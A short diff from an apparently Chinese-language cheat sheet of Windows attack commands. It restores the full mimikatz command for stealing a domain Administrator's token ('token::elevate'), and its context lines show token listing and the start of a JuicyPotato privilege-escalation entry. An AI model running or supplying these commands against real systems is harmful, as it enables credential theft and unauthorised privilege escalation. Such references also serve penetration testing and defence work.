@@ -22,7 +22,7 @@ mimikatz.exe "privilege::debug" "token::list" "exit"
 **2. 窃取令牌**  _[windows]_
 _窃取指定用户的令牌_
 ```
-mimikatz.exe "privilege::debug" "token:<REDACTED> /domainuser:Administrator" "exit"
+mimikatz.exe "privilege::debug" "token::elevate /domainuser:Administrator" "exit"
 ```
 
 **3. JuicyPotato攻击**  _[windows]_
